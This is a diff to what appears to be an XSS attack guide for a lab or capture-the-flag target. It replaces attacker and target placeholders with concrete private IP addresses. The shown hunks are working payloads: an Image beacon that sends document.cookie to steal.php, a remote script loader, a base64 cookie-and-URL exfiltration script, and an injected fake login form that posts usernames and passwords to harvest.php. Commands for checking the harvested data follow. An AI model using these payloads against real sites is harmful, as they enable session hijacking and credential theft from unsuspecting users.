@@ -139,7 +139,7 @@ document.write(), element.innerHTML, element.outerHTML, eval(), setTimeout(strin
 ```html
 <!-- Image loading method (doesn't redirect the victim) -->
 <script>
-  new Image().src = 'http://<ATTACKER_IP>/steal.php?c=' + encodeURIComponent(document.cookie);
+  new Image().src = 'http://172.16.5.200/steal.php?c=' + encodeURIComponent(document.cookie);
 </script>
 ```
 
@@ -170,13 +170,13 @@ Use a browser extension (e.g., Cookie-Editor) or Firefox DevTools (Storage tab) 
 ### EXPLOIT (Remote Script Loading)
 ```html
 <!-- Field-specific tracking -->
-<script src="http://<ATTACKER_IP>/contact_form"></script>
+<script src="http://172.16.5.200/contact_form"></script>
 ```
 
 ### ATTACKER SETUP
 1. Host `contact_form.js` on your server: !nOTE this works!!!!
    ```javascript
-   new Image().src = 'http://<ATTACKER_IP>/log.php?data=' + btoa(document.cookie + ' | ' + document.location);
+   new Image().src = 'http://172.16.5.200/log.php?data=' + btoa(document.cookie + ' | ' + document.location);
    ```
 2. Monitor your server logs for the base64-encoded callback. Decode it to reveal the admin's session or internal URLs.
 
@@ -191,7 +191,7 @@ Use a browser extension (e.g., Cookie-Editor) or Firefox DevTools (Storage tab) 
 ```html
 '><script>
   document.write('<h3>Session Expired. Please login to continue.</h3>');
-  document.write('<form action="http://<ATTACKER_IP>/harvest.php">');
+  document.write('<form action="http://172.16.5.200/harvest.php">');
   document.write('<input type="text" name="user" placeholder="Username">');
   document.write('<input type="password" name="pass" placeholder="Password">');
   document.write('<input type="submit" value="Login">');
@@ -225,7 +225,7 @@ After exploitation:
 
 ```bash
 # Verify Cookie Exfiltration
-cat cookies.txt | grep "<TARGET_IP>"
+cat cookies.txt | grep "172.16.5.25"
 
 # Verify Phishing Harvest
 cat harvest.txt
